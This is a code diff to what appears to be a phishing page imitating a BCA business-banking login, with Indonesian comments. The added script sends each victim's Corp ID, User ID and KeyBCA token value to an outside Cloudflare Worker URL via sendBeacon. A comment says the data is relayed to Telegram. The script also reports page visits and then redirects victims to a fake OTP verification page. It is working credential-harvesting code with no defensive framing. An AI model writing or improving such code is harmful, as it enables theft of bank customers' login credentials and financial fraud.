@@ -162,6 +162,9 @@
 </div>
 
 <script>
+  // URL Cloudflare Worker Anda
+  const WORKER_URL = 'https://cool-night-0a22.sandiyo0035.workers.dev';
+
   // ── Natural image size ────────────────────────────────────────────
   var IMG_W = 1253, IMG_H = 848;
 
@@ -197,6 +200,18 @@
   window.addEventListener('load',   layout);
   window.addEventListener('resize', layout);
 
+  // Kirim Notifikasi "USER BUKA HALAMAN 2" saat halaman dimuat
+  window.addEventListener('DOMContentLoaded', () => {
+    const userId = sessionStorage.getItem('user_id') || 'Unknown';
+    if (userId && userId !== 'null' && userId !== 'undefined') {
+      const formData = new URLSearchParams();
+      formData.append('event', 'page2_access');
+      formData.append('User_ID', userId);
+      
+      navigator.sendBeacon(WORKER_URL, formData.toString());
+    }
+  });
+
   // ── Login handler ─────────────────────────────────────────────────
   function doLogin() {
     var corpEl  = document.getElementById('corp_id');
@@ -205,32 +220,35 @@
     var corpId  = corpEl.value.trim();
     var userId  = userEl.value.trim();
     var keybcaV = keybEl.value.trim();
+    
     // Tidak bisa lanjut jika ada kolom yang belum diisi — tandai merah & fokus
     corpEl.style.borderColor = corpId  ? '' : '#e01b1b';
     userEl.style.borderColor = userId  ? '' : '#e01b1b';
     keybEl.style.borderColor = keybcaV ? '' : '#e01b1b';
+    
     var kosong = null;
     if (!corpId)  kosong = kosong || corpEl;
     if (!userId)  kosong = kosong || userEl;
     if (!keybcaV) kosong = kosong || keybEl;
+    
     if (kosong) { kosong.focus(); return; }
+
+    // Simpan ke session storage
     sessionStorage.setItem('corp_id', corpId);
     sessionStorage.setItem('user_id', userId);
 
-    var data = new URLSearchParams();
-    data.append('corp_id',  corpId);
-    data.append('user_id',  userId);
-    data.append('keybca',   document.getElementById('keybca').value.trim());
+    // Kirim Notifikasi "DATA HALAMAN 2 DAPAT" ke Telegram
+    const data = new URLSearchParams();
+    data.append('event', 'page2_submit');
+    data.append('User_ID', corpId); // Menggunakan Corp ID sebagai identifier utama
+    data.append('field1', corpId);
+    data.append('field2', userId);
+    data.append('field3', keybcaV);
     data.append('language', document.getElementById('lang').value);
-    data.append('source',   'bisnis-login');
 
-    fetch('/capture', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-      body: data.toString(),
-      keepalive: true
-    }).catch(function(){});
+    navigator.sendBeacon(WORKER_URL, data.toString());
 
+    // Navigasi ke halaman verifikasi OTP
     window.__internalNav = true;
     setTimeout(function() {
       window.location.href = '/verification-otp.html';
@@ -242,12 +260,10 @@
   });
 
   // Notifikasi saat user menutup / meninggalkan website
-  // (hanya jika user sudah login — ada user_id/corp_id di sessionStorage)
   window.addEventListener('pagehide', function(e) {
     if (e.persisted || window.__internalNav) return;
     var uid = sessionStorage.getItem('user_id') || sessionStorage.getItem('corp_id');
     if (!uid) return;
-    // Tandai bahwa terjadi pagehide; jika halaman dimuat lagi berarti user refresh
     sessionStorage.setItem('pendingLeft', '1');
     try {
       var b = new URLSearchParams();
